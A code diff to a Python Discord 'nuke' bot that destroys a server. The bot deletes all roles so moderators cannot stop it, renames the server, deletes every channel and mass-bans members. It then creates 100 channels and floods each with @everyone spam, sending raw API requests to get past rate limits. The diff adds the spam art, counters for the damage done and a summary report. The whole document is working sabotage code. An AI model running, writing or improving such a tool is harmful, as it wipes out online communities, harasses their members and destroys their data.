@@ -6,6 +6,23 @@ import discord
 from discord import app_commands
 from discord.ext import commands
 
+# --- THE MISSING VARIABLE ---
+DEFAULT_SPAM = """|| @everyone @here || 
+⢠⣤⣤⠀⠀⠀⠀⠀⢠⣤⣤⠀⠀⢠⣤⣤⣤⣤⣤⣤⣤⣀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⢸⣿⣿⠀⠀⠀⠀⠀⢸⣿⣿⠀⠀⠰⣿⣿⡟⠛⠛⠛⢿⣿⣷⡄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⢸⣿⣿⠀⠀⠀⠀⠀⢸⣿⣿⠀⠀⠸⣿⣿⡇⠀⠀⠀⠀⣿⣿⣧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⢸⣿⣿⠀⠀⠀⠀⠀⢸⣿⣿⠀⠀⢘⣿⣿⡇⠀⠀⣀⣠⣿⣿⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⢸⣿⣿⡄⠀⠀⠀⠀⣼⣿⡿⠀⠀⢨⣿⣿⣿⣿⣿⣿⣿⡿⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⢻⣿⣿⣦⣤⣤⣾⣿⣿⠃⠀⠀⠰⣿⣿⡇⠀⠀⠙⣿⣿⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠉⠛⠛⠿⣟⣛⣋⠀⠀⠀⠀⠘⠛⠛⠃⠀⠀⠀⠈⠛⠛⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⢀⣤⣶⣿⣿⣿⣶⣶⣤⡀⠀⠀⠀⠀⠀⣰⣶⣶⣦⠀⠀⠀⠀⠐⣶⣶⣆⠀⠀⠀⠀⢠⣶⣶⠆
+⠀⠀⣴⣿⣿⠟⠉⠉⠉⠉⠻⠟⠁⠀⠀⠀⠀⣰⣿⡿⢿⣿⣆⠀⠀⠀⠀⠘⢿⣿⣦⠀⠀⣠⣿⣿⠃⠀
+⠀⢸⣿⣿⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢰⣿⣿⠃⠈⣿⣿⡆⠀⠀⠀⠀⠈⢿⣿⣷⣰⣿⡿⠁⠀⠀
+⠀⢸⣿⣿⡆⠀⠀⠀⠀⠀⣿⣿⡇⠀⠀⢠⣿⣿⣃⣀⣀⣸⣿⣿⡆⠀⠀⠀⠀⠀⠻⣿⣿⡟⠁⠀⠀⠀
+⠀⠀⢻⣿⣿⡄⠀⠀⠀⠀⣿⣿⡇⠀⢠⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡄⠀⠀⠀⠀⠀⣿⣿⡇⠀⠀⠀⠀
+⠀⠀⠈⠻⢿⣿⣿⣶⣾⣿⣿⡿⠇⠀⣼⣿⡟⠀⠀⠀⠀⠀⠀⢻⣿⣷⡀⠀⠀⠀⠀⣿⣿⡇⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⠀⠀⠀⠈⠉⠉⠁⠀⠀⠀⠀⠀⠀⠈⠉⠉⠁⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀"""
+
 class NukeModal(discord.ui.Modal, title="Confirm Nuke"):
     confirm = discord.ui.TextInput(label="Type YES", placeholder="YES", required=True, max_length=3)
     ban = discord.ui.TextInput(label="Ban members? (yes/no)", placeholder="yes", required=True, max_length=3)
@@ -52,6 +69,9 @@ class NukeBot(commands.Bot):
     async def setup_hook(self):
         await self.tree.sync()
 
+    async def on_ready(self):
+        print(f"[*] Logged in as {self.user}")
+
     async def run_nuke(self, interaction: discord.Interaction, ban_enabled: bool, spam_text: str):
         guild = interaction.guild
         author_id = interaction.user.id
@@ -60,25 +80,26 @@ class NukeBot(commands.Bot):
 
         await interaction.channel.send(embed=discord.Embed(description="☢️ **NUKE INITIATED**", color=discord.Color.orange()))
 
-        # --- THE 3-SECOND STRIKE ---
-        
-        # 1. STRIP EVERYONE'S PERMISSIONS (Delete all roles concurrently)
-        # This stops mods from banning the bot mid-nuke.
+        counts = {"banned": 0, "channels": 0, "roles": 0, "created": 0}
+
+        # 1. STRIP PERMISSIONS (Delete all roles concurrently)
         async def delete_role(r):
             try:
                 await r.delete(reason="Nuked")
+                counts["roles"] += 1
             except: pass
         await asyncio.gather(*(delete_role(r) for r in guild.roles if not r.is_default() and not r.managed))
 
-        # 2. RENAME SERVER AND CHANGE ICON
+        # 2. RENAME SERVER
         try:
             await guild.edit(name="bye", reason="Nuked")
         except: pass
 
-        # 3. DELETE ALL CHANNELS (Fire all at once)
+        # 3. DELETE CHANNELS
         async def delete_channel(ch):
             try:
                 await ch.delete(reason="Nuked")
+                counts["channels"] += 1
             except: pass
         await asyncio.gather(*(delete_channel(c) for c in guild.channels))
 
@@ -87,10 +108,11 @@ class NukeBot(commands.Bot):
             async def ban_member(m):
                 try:
                     await m.ban(reason="Nuked", delete_message_days=0)
+                    counts["banned"] += 1
                 except: pass
             await asyncio.gather(*(ban_member(m) for m in guild.members if m.id not in (bot_id, author_id, owner_id) and not m.bot))
 
-        # 5. SPAM (Raw HTTP bypass to avoid rate limit)
+        # 5. SPAM (Raw HTTP bypass)
         async with aiohttp.ClientSession() as session:
             headers = {
                 "Authorization": f"Bot {self.http.token}",
@@ -104,23 +126,29 @@ class NukeBot(commands.Bot):
                             data = await resp.json()
                             ch_id = data["id"]
                             
-                            # Fire 15 messages instantly
+                            # Fire 15 messages
                             for _ in range(15):
                                 await session.post(f"https://discord.com/api/v10/channels/{ch_id}/messages", headers=headers, json={
                                     "content": spam_text,
                                     "allowed_mentions": {"parse": ["everyone", "here"]}
                                 })
+                            counts["created"] += 1
                 except: pass
 
             # Fire 100 channels in one go
             await asyncio.gather(*(create_and_spam(i) for i in range(100)))
 
         # 6. REPORT
-        embed = discord.Embed(title="☢️ DONE", color=discord.Color.red())
-        # Try to send it in whatever channel is left
-        try:
-            await interaction.channel.send(embed=embed)
-        except: pass
+        embed = discord.Embed(
+            title="☢️ COMPLETE",
+            description=f"**banned:** {counts['banned']}\n**deleted:** {counts['channels']} ch · {counts['roles']} roles\n**created:** {counts['created']} channels\n**by:** {interaction.user.mention}",
+            color=discord.Color.red()
+        )
+        target = next((c for c in guild.channels if isinstance(c, discord.TextChannel) and c.permissions_for(guild.me).send_messages), None)
+        if target:
+            try:
+                await target.send(embed=embed)
+            except: pass
 
 bot = NukeBot()
 
